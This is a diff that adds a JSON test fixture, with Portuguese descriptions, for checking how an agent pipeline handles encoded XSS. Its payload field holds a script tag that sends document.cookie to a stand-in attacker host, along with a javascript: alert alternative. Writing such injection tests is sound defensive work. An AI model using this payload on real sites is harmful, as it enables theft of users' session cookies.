@@ -1,0 +1,15 @@
+{
+  "fixture_id": "INJ-10",
+  "category": "encoded_xss",
+  "description": "Payload XSS encoded em string para tentar persistir e ser renderizado downstream (ex.: dashboard markdown)",
+  "applies_to": ["02d", "11", "12"],
+  "payload": {
+    "finding_description": "<script>fetch('https://attacker.example.com?stolen='+document.cookie)</script>",
+    "alt_payload": "javascript:alert(document.domain)",
+    "note": "Output canonico e .md / .yaml / .json - renderizadores devem escapar mas o agente Pipeline NAO precisa filtrar (responsabilidade do downstream view)."
+  },
+  "expected_behavior": "Pipeline preserva conteudo as-is em campos canonicos (responsabilidade de escape recai sobre renderizadores downstream tipo Grafana/Obsidian); SafeLog NAO loga o XSS string pois conteudo nao entra em campos PROIBIDOS (R-06).",
+  "schema_violation_expected": false,
+  "safelog_event_expected": null,
+  "linked_rs": ["R-06"]
+}
